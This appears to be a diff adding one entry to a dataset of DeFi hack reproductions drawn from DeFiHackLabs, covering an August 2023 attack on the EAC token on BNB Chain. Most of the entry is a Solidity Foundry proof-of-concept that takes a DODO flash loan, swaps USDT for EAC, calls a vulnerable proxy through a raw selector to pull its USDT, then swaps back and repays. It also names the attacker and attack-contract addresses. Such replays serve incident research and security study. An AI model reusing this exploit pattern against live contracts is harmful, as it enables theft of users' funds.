@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20230801_eac",
+  "slug": "eac_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "EAC",
+  "attack_date": "2023-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "EAC - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$29BNB\n// Attacker : https://bscscan.com/address/0x27e981348c2d1f5b2227c182a9d0ed46eed84946\n// Attack Contract : https://bscscan.com/address/0x20dcf125f0563417d257b98a116c3fea4f0b2db2\n// Attack Tx : https://bscscan.com/tx/0x477f9ee698ac8ae800ffa012ab52fd8de39b58996245c5e39a4233c1ae5f1baa\n\n// @Analysis\n// Twitter Guy : https://twitter.com/bbbb/status/1696520866564350157\n\ncontract ContractTest is Test {\n    address private constant usdt = 0x55d398326f99059fF775485246999027B3197955;\n    address private constant pancakeRouterV2 = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\n    address private constant dodo_pool = 0x26d0c625e5F5D6de034495fbDe1F6e9377185618;\n\n    address private constant proxy = 0xa08a40e0F11090Dcb09967973DF82040bFf63561;\n    address private constant eac = 0x64f291DE10eCd36D5f7b64aaEbC70943CFACE28E;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 31_273_019 - 1);\n        vm.label(usdt, \"USDT\");\n        vm.label(eac, \"EAC\");\n        vm.label(pancakeRouterV2, \"PANCAKE_ROUTER_V2\");\n        vm.label(dodo_pool, \"DODOPool\");\n    }\n\n    function testExploit() public {\n        IDPPOracle(dodo_pool).flashLoan(0, 300_000_000_000_000_008_388_608, address(this), new bytes(1));\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        swap(usdt, eac, IERC20(usdt).balanceOf(address(this)));\n        proxy.call(abi.encodeWithSelector(0xe6a24c3f, IERC20(usdt).balanceOf(proxy)));\n        swap(eac, usdt, IERC20(eac).balanceOf(address(this)));\n        // pay back\n        IERC20(usdt).transfer(msg.sender, 300_000_000_000_000_008_388_608);\n        emit log_named_decimal_uint(\"Attacker USDT balance after exploit\", IERC20(usdt).balanceOf(address(this)), 18);\n    }\n\n    function swap(address tokenIn, address tokenOut, uint256 amountIn) internal {\n        IERC20(tokenIn).approve(pancakeRouterV2, type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = tokenIn;\n        path[1] = tokenOut;\n        IUniswapV2Router(payable(pancakeRouterV2)).swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            amountIn, 0, path, address(this), block.timestamp + 1000\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-08/EAC_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/bbbb/status/1696520866564350157"
+    ]
+  }
+}
